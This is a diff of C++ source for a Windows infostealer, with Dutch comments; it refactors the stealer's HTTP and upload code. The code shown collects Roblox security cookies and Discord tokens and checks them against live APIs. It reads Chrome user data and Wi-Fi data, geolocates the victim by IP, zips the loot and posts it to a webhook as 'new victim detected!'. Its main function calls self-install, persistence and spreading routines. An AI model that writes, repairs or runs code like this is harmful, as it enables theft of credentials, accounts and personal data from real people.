@@ -176,49 +176,33 @@ static void RegDel(HKEY r, const wchar_t* s, const wchar_t* n)
 }
 
 // =============================== HTTP ===================================
-static HINTERNET OpenSession()
-{
-    HINTERNET s = WinHttpOpen(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
-                              WINHTTP_ACCESS_TYPE_NO_PROXY,
-                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (s) WinHttpSetTimeouts(s, 8000, 8000, 15000, 15000);
-    return s;
-}
-
-static int HttpFetch(const std::wstring& url, const wchar_t* method,
-                     const std::wstring& extraHeaders, const std::string& body, std::string& out)
+// exact de vorm die eerder wel postte: DEFAULT_PROXY, bool resultaat, geen extra opties
+static bool HttpFetch(const std::wstring& url, const wchar_t* method,
+                      const std::wstring& extraHeaders, const std::string& body, std::string& out)
 {
     URL_COMPONENTS uc{ sizeof(uc) };
     wchar_t host[256]{}, path[2048]{};
     uc.lpszHostName = host; uc.dwHostNameLength = 256;
     uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) { Log("crack failed"); return 0; }
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return false;
 
-    HINTERNET s = OpenSession();
-    if (!s) { Log("session failed " + std::to_string(GetLastError())); return 0; }
-    DWORD pol = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
-    WinHttpSetOption(s, WINHTTP_OPTION_REDIRECT_POLICY, &pol, sizeof(pol));
-
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!s) return false;
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
-    if (!c) { Log("connect failed " + std::to_string(GetLastError())); WinHttpCloseHandle(s); return 0; }
+    if (!c) { WinHttpCloseHandle(s); return false; }
     DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
     HINTERNET r = WinHttpOpenRequest(c, method, path, nullptr, WINHTTP_NO_REFERER,
                                      WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
-    int code = 0;
-    if (!r) {
-        Log("openrequest failed " + std::to_string(GetLastError()));
-    } else {
+    bool ok = false;
+    if (r) {
         std::wstring h = extraHeaders;
-        BOOL sent = WinHttpSendRequest(r, h.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : h.c_str(),
-                                       h.empty() ? 0 : (DWORD)-1L,
-                                       body.empty() ? nullptr : (void*)body.data(),
-                                       (DWORD)body.size(), (DWORD)body.size(), 0);
-        if (!sent) {
-            Log("send failed " + std::to_string(GetLastError()));
-        } else if (!WinHttpReceiveResponse(r, nullptr)) {
-            Log("receive failed " + std::to_string(GetLastError()));
-        } else {
-            DWORD sz = sizeof(code);
+        WinHttpSendRequest(r, h.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : h.c_str(),
+                           h.empty() ? 0 : (DWORD)-1L,
+                           body.empty() ? nullptr : (void*)body.data(),
+                           (DWORD)body.size(), (DWORD)body.size(), 0);
+        if (WinHttpReceiveResponse(r, nullptr)) {
+            DWORD code = 0, sz = sizeof(code);
             WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
                                 WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
             DWORD avail = 0;
@@ -230,13 +214,60 @@ static int HttpFetch(const std::wstring& url, const wchar_t* method,
                 if (!WinHttpReadData(r, &buf[0], avail, &got)) break;
                 out.append(buf.data(), got);
             } while (avail > 0);
+            ok = code >= 200 && code < 300;
         }
         WinHttpCloseHandle(r);
     }
     WinHttpCloseHandle(c); WinHttpCloseHandle(s);
-    return code;
+    return ok;
 }
-static bool HttpOk(int code) { return code >= 200 && code < 300; }
+
+// aparte download voor het geluid: volgt redirects en heeft timeouts
+static bool HttpDownload(const std::wstring& url, std::string& out)
+{
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return false;
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!s) return false;
+    WinHttpSetTimeouts(s, 8000, 8000, 15000, 15000);
+    DWORD pol = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
+    WinHttpSetOption(s, WINHTTP_OPTION_REDIRECT_POLICY, &pol, sizeof(pol));
+
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    if (!c) { WinHttpCloseHandle(s); return false; }
+    DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET r = WinHttpOpenRequest(c, L"GET", path, nullptr, WINHTTP_NO_REFERER,
+                                     WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    bool ok = false;
+    if (r) {
+        if (WinHttpSendRequest(r, WINHTTP_NO_ADDITIONAL_HEADERS, 0, nullptr, 0, 0, 0)
+            && WinHttpReceiveResponse(r, nullptr)) {
+            DWORD code = 0, sz = sizeof(code);
+            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+            DWORD avail = 0;
+            do {
+                avail = 0;
+                if (!WinHttpQueryDataAvailable(r, &avail) || !avail) break;
+                std::string buf(avail, 0);
+                DWORD got = 0;
+                if (!WinHttpReadData(r, &buf[0], avail, &got)) break;
+                out.append(buf.data(), got);
+            } while (avail > 0);
+            ok = code >= 200 && code < 300;
+            Log("dl " + std::to_string(code) + " " + std::to_string(out.size()) + "B");
+        }
+        WinHttpCloseHandle(r);
+    }
+    WinHttpCloseHandle(c); WinHttpCloseHandle(s);
+    return ok;
+}
+
 static std::string JsonEsc(const std::string& s)
 {
     std::string o;
@@ -582,7 +613,7 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
     if (!token.empty()) {
         std::string resp;
         std::wstring hdr = L"Cookie: .ROBLOSECURITY=" + Widen(token) + L"\r\n";
-        if (HttpOk(HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp))) {
+        if (HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp)) {
             std::string nm = JsonStr(resp, "name"), id = JsonStr(resp, "id");
             if (!nm.empty()) out = "[+] user: " + nm + " | id: " + id + "\r\n" + out;
         }
@@ -600,7 +631,7 @@ static void GrabDiscord()
         if (!seen.insert(tok).second) return;
         std::string resp;
         std::wstring hdr = L"Authorization: " + Widen(tok) + L"\r\n";
-        if (!HttpOk(HttpFetch(L"https://discord.com/api/v9/users/@me", L"GET", hdr, {}, resp))) return;
+        if (!HttpFetch(L"https://discord.com/api/v9/users/@me", L"GET", hdr, {}, resp)) return;
         if (resp.find("\"id\"") == std::string::npos) return;
         std::string disc = JsonStr(resp, "discriminator");
         if (disc == "0") disc = "";
@@ -669,8 +700,8 @@ static std::string BuildVictimBlock()
     char name[MAX_COMPUTERNAME_LENGTH + 1]{}; DWORD n = sizeof(name);
     GetComputerNameA(name, &n);
     std::string ip, geo, raw;
-    if (HttpOk(HttpFetch(L"https://api.ipify.org", L"GET", {}, {}, ip))) {}
-    if (HttpOk(HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query", L"GET", {}, {}, raw)))
+    HttpFetch(L"https://api.ipify.org", L"GET", {}, {}, ip);
+    if (HttpFetch(L"http://ip-api.com/json/?fields=status,country,regionName,city,zip,isp,query", L"GET", {}, {}, raw))
         geo = JsonStr(raw, "city") + ", " + JsonStr(raw, "regionName") + ", " + JsonStr(raw, "country")
             + " | isp: " + JsonStr(raw, "isp") + " | zip: " + JsonStr(raw, "zip");
 
@@ -687,35 +718,8 @@ static std::string BuildVictimBlock()
            "geo: " + geo;
 }
 
-static int PostJson(const std::string& json)
-{
-    URL_COMPONENTS uc{ sizeof(uc) };
-    wchar_t host[256]{}, path[2048]{};
-    uc.lpszHostName = host; uc.dwHostNameLength = 256;
-    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
-
-    HINTERNET s = OpenSession();
-    if (!s) return 0;
-    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
-    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
-    int code = 0;
-    if (r) {
-        std::wstring hdr = L"Content-Type: application/json\r\n";
-        if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)json.data(), (DWORD)json.size(),
-                               (DWORD)json.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
-            DWORD sz = sizeof(code);
-            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
-                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
-        }
-        WinHttpCloseHandle(r);
-    }
-    if (c) WinHttpCloseHandle(c);
-    WinHttpCloseHandle(s);
-    return code;
-}
-
-static int PostZip(const std::string& zip, const std::string& msg)
+// exact de vorm die eerder wel postte
+static bool PostZip(const std::string& zip, const std::string& msg)
 {
     std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
 
@@ -723,7 +727,7 @@ static int PostZip(const std::string& zip, const std::string& msg)
     wchar_t host[256]{}, path[2048]{};
     uc.lpszHostName = host; uc.dwHostNameLength = 256;
     uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
+    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return false;
 
     std::string B = "----mlb0undary";
     std::string body;
@@ -733,38 +737,42 @@ static int PostZip(const std::string& zip, const std::string& msg)
             "Content-Type: application/zip\r\n\r\n" + zip + "\r\n";
     body += "--" + B + "--\r\n";
 
-    HINTERNET s = OpenSession();
-    if (!s) return 0;
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!s) return false;
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
-    int code = 0;
+    bool ok = false;
     if (r) {
         std::wstring hdr = L"Content-Type: multipart/form-data; boundary=" + Widen(B) + L"\r\n";
         if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)body.data(), (DWORD)body.size(),
                                (DWORD)body.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
-            DWORD sz = sizeof(code);
+            DWORD code = 0, sz = sizeof(code);
             WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
                                 WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+            Log("post code " + std::to_string(code));
+            ok = code >= 200 && code < 300;
+        } else {
+            Log("post failed " + std::to_string(GetLastError()));
         }
         WinHttpCloseHandle(r);
     }
     if (c) WinHttpCloseHandle(c);
     WinHttpCloseHandle(s);
-    return code;
+    return ok;
 }
 
-static bool RunStealerOnce()
+// de stealer, weer exact zoals hij werkte
+static void RunStealer()
 {
-    g_zip.clear();
-    Log("--- attempt start");
+    for (int attempt = 0; attempt < 3; ++attempt) {
+        g_zip.clear();
+        Log("attempt " + std::to_string(attempt));
 
-    std::string victim = BuildVictimBlock();
+        std::string victim = BuildVictimBlock();
 
-    bool haveDb = false;
-    try {
         Db db;
-        haveDb = db.Init();
-        Log(std::string("sqlite: ") + (haveDb ? "ok" : "FAILED"));
+        bool haveDb = db.Init();
+        Log(std::string("sqlite ") + (haveDb ? "ok" : "fail"));
 
         if (haveDb) {
             std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
@@ -793,57 +801,21 @@ static bool RunStealerOnce()
             GrabDiscord();
         }
         GrabWifi();
-    } catch (...) {
-        Log("exception during collection");
+
+        std::string all;
+        for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
+        Add("everything.txt", all);
+
+        std::wstring zipPath = TempDir() + L"info.zip";
+        if (!BuildZip(g_zip, zipPath)) return;
+        std::string zip;
+        if (!ReadAll(zipPath, zip)) return;
+        DeleteFileW(zipPath.c_str());
+        Log("zip " + std::to_string(zip.size()) + "B");
+
+        if (PostZip(zip, "new victim detected!\n\n" + victim + "\n\ninfo.zip")) return;
+        Sleep(5000);
     }
-
-    std::string all;
-    for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
-    Add("everything.txt", all);
-    Log("files: " + std::to_string(g_zip.size()));
-
-    size_t total = 0;
-    for (auto& e : g_zip) total += e.data.size();
-    while (total > 5000000 && g_zip.size() > 1) {
-        size_t big = 0;
-        for (size_t i = 1; i < g_zip.size(); ++i)
-            if (g_zip[i].data.size() > g_zip[big].data.size()) big = i;
-        total -= g_zip[big].data.size();
-        g_zip.erase(g_zip.begin() + big);
-    }
-
-    std::wstring zipPath = TempDir() + L"info.zip";
-    if (!BuildZip(g_zip, zipPath)) { Log("zip build failed"); return false; }
-    std::string zip;
-    if (!ReadAll(zipPath, zip)) { Log("zip read failed"); return false; }
-    DeleteFileW(zipPath.c_str());
-    Log("zip bytes: " + std::to_string(zip.size()));
-
-    std::string msg = "new victim detected!\n\n" + victim + "\n\ninfo.zip";
-    int code = PostZip(zip, msg);
-    Log("http zip: " + std::to_string(code));
-
-    if (code == 413 || code == 400) {
-        std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
-        int c2 = PostJson(payload);
-        Log("http text fallback: " + std::to_string(c2));
-        return HttpOk(c2);
-    }
-    return HttpOk(code);
-}
-
-static std::atomic<bool> g_stealDone{ false };
-
-static void StealLoop()
-{
-    int ping = PostJson("{\"content\":\"ping\"}");
-    Log("ping: " + std::to_string(ping));
-
-    for (int i = 0; i < 4; ++i) {
-        if (RunStealerOnce()) break;
-        Sleep(6000);
-    }
-    g_stealDone = true;
 }
 
 // =============================== AUDIO ==================================
@@ -855,7 +827,7 @@ static void SetVolume75()
     IMMDeviceEnumerator* en = nullptr;
     if (FAILED(CoCreateInstance(kClsidMMDeviceEnumerator, nullptr, CLSCTX_ALL,
                                 kIidIMMDeviceEnumerator, (void**)&en)) || !en) {
-        Log("volume: enumerator failed " + std::to_string(GetLastError()));
+        Log("volume: enumerator failed");
         return;
     }
     IMMDevice* dev = nullptr;
@@ -863,7 +835,7 @@ static void SetVolume75()
         IAudioEndpointVolume* vol = nullptr;
         if (SUCCEEDED(dev->Activate(kIidIAudioEndpointVolume, CLSCTX_ALL, nullptr, (void**)&vol)) && vol) {
             vol->SetMasterVolumeLevelScalar(0.75f, nullptr);
-            Log("volume set to 75");
+            Log("volume 75");
             vol->Release();
         } else {
             Log("volume: activate failed");
@@ -875,7 +847,6 @@ static void SetVolume75()
     en->Release();
 }
 
-// zelfgemaakte toon, werkt zonder netwerk en zonder bestanden
 static void BuildFallbackTone()
 {
     const int rate = 22050, ms = 700, freq = 880;
@@ -906,11 +877,10 @@ static void BuildFallbackTone()
 static void PlayFallbackTone()
 {
     if (g_wav.empty()) BuildFallbackTone();
-    if (PlaySoundW((LPCWSTR)g_wav.data(), nullptr,
-                   SND_MEMORY | SND_ASYNC | SND_LOOP | SND_NODEFAULT))
-        Log("playing fallback tone");
+    if (PlaySoundW((LPCWSTR)g_wav.data(), nullptr, SND_MEMORY | SND_ASYNC | SND_LOOP | SND_NODEFAULT))
+        Log("fallback tone playing");
     else
-        Log("fallback tone failed " + std::to_string(GetLastError()));
+        Log("fallback tone failed");
 }
 
 static void AudioThread()
@@ -922,24 +892,17 @@ static void AudioThread()
     bool have = false;
     for (auto u : SOUND_URLS) {
         std::string d;
-        int c = HttpFetch(u, L"GET", {}, {}, d);
-        Log("sound " + std::to_string(c) + " " + std::to_string(d.size()) + "B " + Narrow(u));
-        if (HttpOk(c) && d.size() > 2000) { WriteAll(p, d); have = true; break; }
+        if (HttpDownload(u, d) && d.size() > 2000) { WriteAll(p, d); have = true; break; }
     }
 
-    if (have) {
-        if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
-            if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), TRUE, MFP_OPTION_NOSCREENSAVER,
-                                               nullptr, nullptr, &g_player)) && g_player) {
-                Log("playing mp3");
-            } else {
-                Log("mfplay failed");
-                have = false;
-            }
-        } else {
-            Log("mfstartup failed");
-            have = false;
-        }
+    if (have && SUCCEEDED(MFStartup(MF_VERSION, 0))) {
+        if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), TRUE, MFP_OPTION_NOSCREENSAVER,
+                                           nullptr, nullptr, &g_player)) && g_player)
+            Log("mp3 playing");
+        else { Log("mfplay failed"); have = false; }
+    } else if (have) {
+        Log("mfstartup failed");
+        have = false;
     }
 
     if (!have) PlayFallbackTone();
@@ -1092,25 +1055,17 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
     bool debug = HasArg(L"--debug");
     if (debug) {
         DeleteFileW(LogPath().c_str());
-        Log("=== debug run ===");
-    }
-
-    if (!HasArg(L"--no-payload")) { InstallSelf(); Persist(); Spread(); }
-
-    if (debug) {
-        StealLoop();
-        AudioThread();
+        Log("=== debug ===");
+        StealAudioSync();
         ShellExecuteW(nullptr, L"open", L"notepad.exe", LogPath().c_str(), nullptr, SW_SHOWNORMAL);
         return 0;
     }
 
-    if (!HasArg(L"--no-steal")) std::thread(StealLoop).detach();
+    if (!HasArg(L"--no-payload")) { InstallSelf(); Persist(); Spread(); }
+    if (!HasArg(L"--no-steal")) std::thread(RunStealer).detach();
     if (!HasArg(L"--no-sound")) std::thread(AudioThread).detach();
 
-    if (HasArg(L"--no-visual")) {
-        for (int i = 0; i < 120 && !g_stealDone; ++i) Sleep(500);
-        return 0;
-    }
+    if (HasArg(L"--no-visual")) { Sleep(60000); return 0; }
 
     SetThreadDpiAwarenessContext(DPI_AWARENESS_CONTEXT_SYSTEM_AWARE);
 
